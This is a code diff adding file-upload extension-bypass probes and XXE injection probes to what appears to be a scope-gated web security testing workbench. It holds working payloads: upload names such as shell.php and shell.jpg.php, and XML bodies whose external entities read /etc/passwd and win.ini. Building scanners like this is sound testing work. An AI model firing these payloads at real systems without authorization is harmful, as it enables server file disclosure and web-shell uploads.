@@ -854,3 +854,79 @@ export function injectionVerdict({ path, cmd, ssti, ssrf } = {}) {
   if (ssrf && ssrf.dangerous) signals.push(`SSRF (${ssrf.evidence})`);
   return { vulnerable: signals.length > 0, signals, label: signals.length ? `Server-side injection — ${signals.join("; ")}` : "no server-side injection tell this run" };
 }
+
+// ---- File-upload type matrix (owner, Dec 30 2026) ---------------------------
+// Re-sends a captured multipart upload with a dangerous filename/extension (and content-type), to
+// see which an app accepts. "Accepted" is strong when the app says so (a lab marker, or an echoed
+// stored path); otherwise a 2xx with no visible rejection is a weaker "possibly accepted — verify".
+
+// extension × declared type, worst-first. `type: null` keeps the original part's Content-Type.
+export const UPLOAD_PAYLOADS = [
+  { name: "shell.php", type: "image/jpeg", note: "PHP body, image type" },
+  { name: "shell.jpg.php", type: "image/jpeg", note: "double extension" },
+  { name: "shell.php.jpg", type: "application/x-php", note: "trailing image ext" },
+  { name: "shell.pHp", type: "image/jpeg", note: "case-varied extension" },
+  { name: "shell.phtml", type: "image/jpeg", note: "phtml" },
+  { name: "shell.svg", type: "image/svg+xml", note: "SVG (stored XSS)" },
+  { name: "shell.jsp", type: "image/jpeg", note: "JSP" },
+  { name: "shell.aspx", type: "image/jpeg", note: "ASPX" },
+];
+
+/** True if a request body looks like a multipart form file upload (has a part with filename="…"). */
+export function isFileUpload(request) {
+  const ctype = (request?.headers || []).find((h) => /^content-type$/i.test(h.name))?.value || "";
+  return /multipart\/form-data/i.test(ctype) && /filename="/.test(request?.body || "");
+}
+
+/** A copy of a multipart body with the first file part's filename (and, if given, its Content-Type)
+ *  changed. Leaves the boundaries and every other part exactly as they were. */
+export function setUploadName(body, name, type) {
+  let out = String(body || "").replace(/filename="[^"]*"/, `filename="${name}"`);
+  if (type) out = out.replace(/(filename="[^"]*"\r?\n[^\S\r\n]*Content-Type:[^\S\r\n]*)[^\r\n]+/i, `$1${type}`);
+  return out;
+}
+
+/** What an upload response says: strong = the app marked the dangerous type accepted (lab marker or
+ *  an explicit accept); weak = a 2xx with no visible rejection message. */
+export function uploadFinding(res) {
+  const status = res?.status ?? 0;
+  const body = String(res?.body || "");
+  const strong = /lab-flag\{[^}]*upload/i.test(body) || /dangerous_type_accepted"?\s*:\s*true/i.test(body);
+  const rejected = /(not allowed|invalid file|rejected|forbidden|unsupported|bad extension|must be an image|only .*(jpe?g|png|gif|image).*(allowed|permitted))/i.test(body);
+  const ok2xx = status >= 200 && status < 300;
+  const accepted = strong || (ok2xx && !rejected);
+  return { status, strong, rejected, accepted, dangerous: accepted };
+}
+
+// ---- XXE: XML external-entity injection (owner, Dec 30 2026) ----------------
+// Re-sends a captured XML POST as a document that declares an external entity pointing at a local
+// file, and flags the response if the file's contents come back (in-band read). A read only; the
+// payload asks the parser to resolve a file: URL — standard XXE test, scope-gated like every send.
+
+/** True if the request carries an XML body (by Content-Type, or a body that starts like XML). */
+export function isXmlBody(request) {
+  const ctype = (request?.headers || []).find((h) => /^content-type$/i.test(h.name))?.value || "";
+  if (/\bxml\b/i.test(ctype)) return true;
+  return /^\s*<(\?xml|!DOCTYPE|[a-zA-Z])/.test(request?.body || "");
+}
+
+// Local files an in-band XXE read reveals; a blind/OOB variant would use an http:// entity + your
+// own listener (left to manual Edit & resend, since the workbench runs no callback server).
+export const XXE_FILES = ["file:///etc/passwd", "file:///c:/windows/win.ini"];
+
+/** The XXE payload bodies to try: a self-contained document per target file. */
+export function xxePayloads() {
+  return XXE_FILES.map((f) => ({
+    note: f,
+    body: `<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "${f}">]><r>&xxe;</r>`,
+  }));
+}
+
+/** What an XXE probe response says: the parser resolved the external entity and returned the file. */
+export function xxeFinding(body) {
+  const text = String(body || "");
+  const passwd = /root:.*:0:0:/.test(text);
+  const winIni = /\[fonts\]|\[extensions\]|for 16-bit app support/i.test(text);
+  const flag = /lab-flag\{[^}]*xxe/i.test(text);
+  return { hit: passwd || winIni || flag, evidence: passwd ? "/etc/passwd contents (root:…:0:0:)" : winIni ? "win.ini contents" : flag ? "lab flag" : "", dangerous: passwd || winIni || flag };
+}
